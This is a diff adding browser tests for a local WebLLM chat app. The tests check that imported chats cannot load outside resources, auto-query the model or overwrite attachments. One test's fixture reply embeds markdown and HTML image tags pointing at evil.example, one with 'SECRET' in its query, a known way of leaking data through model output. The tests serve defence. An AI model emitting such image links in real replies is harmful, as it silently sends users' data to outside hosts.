@@ -1,0 +1,110 @@
+// Nothing shown in a chat may contact another address by itself, and
+// imported chats can't break the app or ask the model anything. (The
+// fixture fails any test in which a request leaves localhost.)
+import { test, expect, check, sleep, sent, seedStorage, send, readChats, readAttachments, attachText } from "../support/fixtures.js";
+
+test.use({ fakeWorker: true });
+
+const M = "Qwen2.5-0.5B-Instruct-q4f32_1-MLC";
+const user = content => ({ role: "user", content });
+const reply = content => ({ role: "assistant", content });
+
+async function start(page) {
+  await seedStorage(page, {
+    "webllm-settings": { model: M, defaultPersona: "friendly", settingsVersion: 2 },
+    "webllm-cached-models": [M],
+    "webllm-model-health": { [M]: { ok: true } },
+  });
+  await page.goto("/");
+  await expect(page.locator(".status-bar")).toContainText("Model loaded successfully");
+}
+
+async function importChats(page, sessions, expected) {
+  await page.click("button[title=Settings]");
+  await page.locator("input.import-chats-input").setInputFiles({
+    name: "chats.json", mimeType: "application/json",
+    buffer: Buffer.from(JSON.stringify({ version: 1, type: "webllm-sessions", sessions })),
+  });
+  await page.click("text=Back");
+  await expect(page.locator(".status-bar")).toContainText(expected);
+}
+
+async function open(page, title) {
+  await page.click('button[title="Chat history"]');
+  await page.click(`.session-item:has-text("${title}")`);
+}
+
+test("an image in a reply is a link, and loads nothing", async ({ page }) => {
+  await start(page);
+  await importChats(page, [{ id: "i", title: "Images", messages: [user("q"), reply(
+    "Here ![a chart](https://evil.example/leak?d=SECRET)\n\n![][r] <img src='https://evil.example/raw'>\n\n[r]: https://evil.example/ref\n\n<think>![t](https://evil.example/think)</think>")] }], "Imported 1 session");
+  await open(page, "Images");
+  const md = page.locator(".message.assistant .md");
+  await expect(md.locator('a[href="https://evil.example/leak?d=SECRET"]').first()).toHaveText("🖼 a chart");
+  expect(await page.locator(".message img").count()).toBe(0);
+  await sleep(300);
+});
+
+test("the page's policy blocks other addresses even if markup gets through", async ({ page }) => {
+  await start(page);
+  const blocked = await page.evaluate(async () => {
+    const seen = [];
+    document.addEventListener("securitypolicyviolation", e => seen.push(e.effectiveDirective));
+    document.body.insertAdjacentHTML("beforeend",
+      `<img src="http://localhost:1/x.png"><div style="background:url(http://localhost:1/y.png)">.</div>`);
+    await fetch("http://localhost:1/").catch(() => {});
+    await new Promise(r => setTimeout(r, 300));
+    return seen.sort();
+  });
+  expect(blocked).toEqual(["connect-src", "img-src", "img-src"]);
+});
+
+test("the app itself stays within the policy", async ({ page }) => {
+  const problems = [];
+  page.on("console", m => /Content Security Policy/i.test(m.text()) && problems.push(m.text()));
+  page.on("pageerror", e => problems.push(e.message));
+  await start(page);
+  await send(page, "md");
+  await page.click("button[title=Settings]");
+  await sleep(500);
+  expect(problems).toEqual([]);
+});
+
+test("damaged chats are skipped; the good ones are imported and open", async ({ page }) => {
+  await start(page);
+  await importChats(page, [
+    { id: "bad1", messages: [null] },
+    { id: { a: 1 }, messages: [user("x")] },
+    { id: "bad2", messages: [user(42)] },
+    { id: "good", title: "Good chat", messages: [user("q"), reply("the good answer")] },
+  ], "Imported 1 new session, skipped 3 damaged chats");
+  expect((await readChats(page)).map(c => c.id)).toEqual(["good"]);
+  await open(page, "Good chat");
+  await expect(page.locator(".message.assistant")).toContainText("the good answer");
+  // Saving still works afterwards
+  await send(page, "and then?");
+  expect((await readChats(page))[0].messages.length).toBeGreaterThanOrEqual(4);
+});
+
+test("an imported question isn't asked until Retry is pressed", async ({ page }) => {
+  await start(page);
+  await importChats(page, [{ id: "t", title: "Unanswered", messages: [user("do this unasked")] }], "Imported 1 session");
+  await open(page, "Unanswered");
+  await expect(page.locator(".message.assistant")).toContainText("imported without an answer");
+  await sleep(300);
+  check((await sent(page, "generate")).length === 0, "nothing was asked");
+  await page.click('.msg-action:has-text("Retry")');
+  await expect(page.locator(".message.assistant")).toContainText("to do this unasked");
+});
+
+test("an imported document can't replace one of another chat", async ({ page }) => {
+  await start(page);
+  await attachText(page, "mine.txt", "My own notes.");
+  await send(page, "hello");
+  const [mine] = await readAttachments(page);
+  await importChats(page, [{ id: "x", title: "X", messages: [user("q"), reply("a")],
+    attachments: [{ id: mine.id, name: "theirs.txt", text: "Not yours." }] }], "Imported 1 session");
+  const all = await readAttachments(page);
+  expect(all.map(a => a.text).sort()).toEqual(["My own notes.", "Not yours."]);
+  expect(all.find(a => a.id === mine.id).text).toBe("My own notes.");
+});
